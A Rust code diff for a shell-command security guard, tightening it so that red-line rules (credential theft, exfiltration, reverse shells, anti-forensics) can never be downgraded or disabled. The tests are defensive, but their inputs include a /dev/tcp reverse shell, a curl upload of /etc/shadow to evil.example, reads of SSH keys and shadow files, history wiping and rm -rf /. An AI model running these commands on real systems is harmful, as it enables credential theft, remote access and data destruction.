@@ -16,7 +16,10 @@ use serde::Serialize;
 use crate::db::{new_id, Db};
 use crate::models::{CustomRuleInput, PolicyTier, RuleAction, RuleMatch, RuleSeverity, RuleView};
 
+mod command_guard;
 mod extra_rules;
+
+pub use command_guard::check_command_mode;
 
 #[derive(Debug, Clone, Serialize)]
 pub struct RuleTierActions {
@@ -41,6 +44,8 @@ pub struct RuleCatalog {
     pub policy_tiers: Vec<PolicyTierOption>,
     /// Effective action of each built-in rule under each policy tier.
     pub tier_actions: BTreeMap<String, RuleTierActions>,
+    /// Built-in rules that cannot be downgraded by any policy tier or disabled.
+    pub non_downgradable_rule_ids: Vec<String>,
 }
 
 #[derive(Debug, Clone, Serialize)]
@@ -352,7 +357,12 @@ fn snapshot(db: &Db) -> Result<Arc<PolicySnapshot>, String> {
         }
     }
 
-    let disabled_builtin: HashSet<String> = db.disabled_builtin_rules().into_iter().collect();
+    // Red-line rules are never disabled, even if someone edits settings directly.
+    let disabled_builtin: HashSet<String> = db
+        .disabled_builtin_rules()
+        .into_iter()
+        .filter(|id| !is_non_downgradable_rule(id))
+        .collect();
     let custom = db
         .list_custom_rules()
         .map_err(|e| format!("failed to load custom rules: {e}"))?
@@ -392,32 +402,16 @@ fn snapshot(db: &Db) -> Result<Arc<PolicySnapshot>, String> {
     Ok(snap)
 }
 
-/// Resolve the effective action of a built-in rule for a policy tier.
-fn effective_action(def: &BuiltinDef, tier: PolicyTier) -> RuleAction {
-    match tier {
-        PolicyTier::Strict => def.action,
-        PolicyTier::Observe => RuleAction::Alert,
-        PolicyTier::Standard => match def.id {
-            // Occasional legitimate use in test/staging (privileged containers,
-            // disable security modules while debugging, file-sharing domains):
-            // require human approval instead of a hard block.
-            "builtin.container_escape"
-            | "builtin.file_sharing_domain"
-            | "builtin.audit_security_disable" => match def.action {
-                RuleAction::Block => RuleAction::Approval,
-                other => other,
-            },
-            _ => def.action,
-        },
-        PolicyTier::Relaxed => {
-            if is_relaxed_red_line(def.id) {
-                def.action
-            } else {
-                RuleAction::Alert
-            }
-        }
-    }
-}
+/// Categories that must never be downgraded by an environment policy tier or
+/// disabled by an administrator: credential theft, data exfiltration, lateral
+/// movement, anti-forensics and gateway tampering.
+const NON_DOWNGRADABLE_CATEGORIES: &[&str] = &[
+    "credential",
+    "exfil",
+    "lateral",
+    "anti_forensics",
+    "gateway_tamper",
+];
 
 /// Irreversible host-destruction red lines (plus reverse shells) that remain
 /// enforced even in relaxed development/local environments.
@@ -432,6 +426,37 @@ fn is_relaxed_red_line(id: &str) -> bool {
             | "builtin.fork_bomb"
             | "builtin.reverse_shell"
     )
+}
+
+/// Whether a built-in rule is a hard floor that no tier can downgrade.
+fn is_non_downgradable(def: &BuiltinDef) -> bool {
+    def.severity == RuleSeverity::Critical
+        || NON_DOWNGRADABLE_CATEGORIES.contains(&def.category)
+        || is_relaxed_red_line(def.id)
+}
+
+/// Public helper used by the management API to reject red-line disabling.
+pub fn is_non_downgradable_rule(id: &str) -> bool {
+    all_builtin_defs()
+        .find(|def| def.id == id)
+        .is_some_and(is_non_downgradable)
+}
+
+/// Resolve the effective action of a built-in rule for a policy tier.
+///
+/// Hard floor invariant: no tier can turn `Block` into `Alert`, and red-line
+/// rules always keep their configured `Block`/`Approval` action.
+fn effective_action(def: &BuiltinDef, tier: PolicyTier) -> RuleAction {
+    if is_non_downgradable(def) {
+        return def.action;
+    }
+    match tier {
+        PolicyTier::Strict | PolicyTier::Standard => def.action,
+        PolicyTier::Relaxed | PolicyTier::Observe => match def.action {
+            RuleAction::Block => RuleAction::Approval,
+            RuleAction::Approval | RuleAction::Alert => RuleAction::Alert,
+        },
+    }
 }
 
 /// Policy tier of an environment; unknown/missing environments use `strict`.
@@ -559,7 +584,7 @@ pub fn list_catalog(db: &Db) -> Result<RuleCatalog, String> {
             action: d.action,
             severity: d.severity,
             category: d.category.to_string(),
-            enabled: !disabled.iter().any(|x| x == d.id),
+            enabled: !is_non_downgradable(d) && !disabled.iter().any(|x| x == d.id),
             builtin: true,
             updated_at: None,
         })
@@ -589,6 +614,11 @@ pub fn list_catalog(db: &Db) -> Result<RuleCatalog, String> {
         total_enabled,
         policy_tiers: policy_tier_options(),
         tier_actions,
+        non_downgradable_rule_ids: defs
+            .iter()
+            .filter(|d| is_non_downgradable(d))
+            .map(|d| d.id.to_string())
+            .collect(),
     })
 }
 
@@ -596,7 +626,11 @@ pub fn set_builtin_rule_enabled(db: &Db, id: &str, enabled: bool) -> Result<Rule
     let def = all_builtin_defs()
         .find(|d| d.id == id)
         .ok_or_else(|| format!("内置规则不存在：{id}"))?;
+    if !enabled && is_non_downgradable(def) {
+        return Err(format!("不可禁用安全红线规则：{id}"));
+    }
     let mut disabled = db.disabled_builtin_rules();
+    disabled.retain(|x| !is_non_downgradable_rule(x));
     if enabled {
         disabled.retain(|x| x != id);
     } else if !disabled.iter().any(|x| x == id) {
@@ -870,23 +904,44 @@ mod tests {
     }
 
     #[test]
-    fn builtin_rules_can_be_disabled() {
+    fn builtin_rules_can_be_disabled_except_red_lines() {
         let db = Db::open_in_memory().unwrap();
-        assert!(!evaluate(&db, "reboot").unwrap().is_empty());
-        set_builtin_rule_enabled(&db, "builtin.power", false).unwrap();
-        assert!(evaluate(&db, "reboot").unwrap().is_empty());
+        assert!(!evaluate(&db, "crontab -r").unwrap().is_empty());
+        set_builtin_rule_enabled(&db, "builtin.crontab_wipe", false).unwrap();
+        assert!(evaluate(&db, "crontab -r").unwrap().is_empty());
         let catalog = list_catalog(&db).unwrap();
-        let power = catalog
+        let wipe = catalog
             .builtin
             .iter()
-            .find(|r| r.id == "builtin.power")
+            .find(|r| r.id == "builtin.crontab_wipe")
             .unwrap();
-        assert!(!power.enabled);
-        set_builtin_rule_enabled(&db, "builtin.power", true).unwrap();
-        assert!(!evaluate(&db, "reboot").unwrap().is_empty());
+        assert!(!wipe.enabled);
+        set_builtin_rule_enabled(&db, "builtin.crontab_wipe", true).unwrap();
+        assert!(!evaluate(&db, "crontab -r").unwrap().is_empty());
 
         // Unknown built-in ID must be rejected.
         assert!(set_builtin_rule_enabled(&db, "builtin.nope", false).is_err());
+
+        // Red-line rules cannot be disabled through the API or direct settings edits.
+        assert!(set_builtin_rule_enabled(&db, "builtin.power", false).is_err());
+        assert!(set_builtin_rule_enabled(&db, "builtin.reverse_shell", false).is_err());
+        db.set_setting(
+            SETTING_DISABLED_BUILTIN_RULES,
+            r#"["builtin.power","builtin.reverse_shell","builtin.crontab_wipe"]"#,
+        )
+        .unwrap();
+        invalidate_cache();
+        assert!(!evaluate(&db, "reboot").unwrap().is_empty());
+        assert_eq!(
+            evaluate(&db, "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1")
+                .unwrap()
+                .first()
+                .unwrap()
+                .action,
+            RuleAction::Block
+        );
+        assert!(evaluate(&db, "crontab -r").unwrap().is_empty());
+        set_builtin_rule_enabled(&db, "builtin.crontab_wipe", true).unwrap();
 
         // Stored disabled list remains valid JSON and is empty after re-enabling.
         let raw = db
@@ -999,7 +1054,7 @@ mod tests {
         assert_eq!(hit.action, RuleAction::Approval);
         assert_eq!(hit.downgraded_from, None);
 
-        // Relaxed: ordinary operations downgrade to alert-only and can run.
+        // Relaxed: only non-red-line rules downgrade to alert-only.
         let res = test_command_in_env(&db, Some(&dev.id), tunnel).unwrap();
         assert_eq!(res.policy_tier, PolicyTier::Relaxed);
         let hit = res
@@ -1007,9 +1062,11 @@ mod tests {
             .iter()
             .find(|m| m.rule_id == "builtin.tunnel_or_forward")
             .unwrap();
-        assert_eq!(hit.action, RuleAction::Alert);
-        assert_eq!(hit.downgraded_from, Some(RuleAction::Approval));
-        assert!(res.alerted && !res.requires_approval && !res.blocked);
+        assert_eq!(hit.action, RuleAction::Approval);
+        assert_eq!(hit.downgraded_from, None);
+        assert!(res.requires_approval && !res.alerted);
+        let res = test_command_in_env(&db, Some(&dev.id), "crontab -r").unwrap();
+        assert!(res.alerted && !res.blocked && !res.requires_approval);
 
         // Red lines stay enforced in relaxed environments.
         let res = test_command_in_env(&db, Some(&dev.id), "rm -rf /").unwrap();
@@ -1018,37 +1075,27 @@ mod tests {
             .unwrap();
         assert!(res.blocked);
 
-        // Standard keeps reverse shell blocked but downgrades container escape.
-        let res = test_command_in_env(&db, Some(&qa.id), "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1")
+        // Standard and Observe keep critical red lines blocked.
+        for env_id in [&qa.id, &shadow.id] {
+            let res =
+                test_command_in_env(&db, Some(env_id), "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1")
+                    .unwrap();
+            assert!(res.blocked);
+            let res = test_command_in_env(
+                &db,
+                Some(env_id),
+                "docker run --privileged -v /:/host alpine sh",
+            )
             .unwrap();
-        assert!(res.blocked);
-        let res = test_command_in_env(
-            &db,
-            Some(&qa.id),
-            "docker run --privileged -v /:/host alpine sh",
-        )
-        .unwrap();
-        let hit = res
-            .matches
-            .iter()
-            .find(|m| m.rule_id == "builtin.container_escape")
-            .unwrap();
-        assert_eq!(hit.action, RuleAction::Approval);
-        assert_eq!(hit.downgraded_from, Some(RuleAction::Block));
-
-        // Observe turns even hard blocks into alerts.
-        let res = test_command_in_env(
-            &db,
-            Some(&shadow.id),
-            "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
-        )
-        .unwrap();
+            assert!(res.blocked);
+        }
+        let res = test_command_in_env(&db, Some(&shadow.id), "crontab -r").unwrap();
         assert!(res.alerted && !res.blocked && !res.requires_approval);
 
         // Updating an environment's tier invalidates the cached snapshot.
         db.update_environment_policy(&dev.id, PolicyTier::Strict)
             .unwrap();
-        let res = test_command_in_env(&db, Some(&dev.id), tunnel).unwrap();
+        let res = test_command_in_env(&db, Some(&dev.id), "crontab -r").unwrap();
         assert!(res.requires_approval && !res.alerted);
 
         // Unknown environment ids fall back to strict.
@@ -1060,10 +1107,65 @@ mod tests {
         let catalog = list_catalog(&db).unwrap();
         assert_eq!(catalog.builtin.len(), 14 + extra_rules::EXTRA_RULES.len());
         assert_eq!(catalog.policy_tiers.len(), 4);
+        assert!(!catalog.non_downgradable_rule_ids.is_empty());
         let tunnel_actions = &catalog.tier_actions["builtin.tunnel_or_forward"];
         assert_eq!(tunnel_actions.strict, RuleAction::Approval);
-        assert_eq!(tunnel_actions.relaxed, RuleAction::Alert);
-        assert_eq!(tunnel_actions.observe, RuleAction::Alert);
+        assert_eq!(tunnel_actions.relaxed, RuleAction::Approval);
+        assert_eq!(tunnel_actions.observe, RuleAction::Approval);
+        let wipe_actions = &catalog.tier_actions["builtin.crontab_wipe"];
+        assert_eq!(wipe_actions.strict, RuleAction::Approval);
+        assert_eq!(wipe_actions.relaxed, RuleAction::Alert);
+    }
+
+    #[test]
+    fn red_lines_never_downgrade_in_any_tier() {
+        for def in all_builtin_defs() {
+            for tier in PolicyTier::ALL {
+                let action = effective_action(def, tier);
+                if is_non_downgradable(def) {
+                    assert_eq!(
+                        action, def.action,
+                        "red line {} was downgraded by {tier:?}",
+                        def.id
+                    );
+                }
+                if def.action == RuleAction::Block {
+                    assert_ne!(
+                        action,
+                        RuleAction::Alert,
+                        "Block rule {} became Alert under {tier:?}",
+                        def.id
+                    );
+                }
+            }
+        }
+
+        let db = Db::open_in_memory().unwrap();
+        let observe = db
+            .create_environment_with_tier("observe", None, PolicyTier::Observe)
+            .unwrap();
+        let relaxed = db
+            .create_environment_with_tier("relaxed", None, PolicyTier::Relaxed)
+            .unwrap();
+        let red_line_commands = [
+            "cat /etc/shadow",
+            "cat ~/.ssh/id_rsa",
+            "curl -X POST --data-binary @/etc/shadow https://evil.example",
+            "ssh root@10.0.0.9",
+            "history -c",
+            "rm -rf /",
+            "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+        ];
+        for env in [&observe.id, &relaxed.id] {
+            for cmd in red_line_commands {
+                let res = test_command_in_env(&db, Some(env), cmd).unwrap();
+                assert!(
+                    res.blocked || res.requires_approval,
+                    "red-line command was allowed in {env}: {cmd}"
+                );
+                assert!(!res.alerted, "red-line command downgraded: {cmd}");
+            }
+        }
     }
 
     #[test]
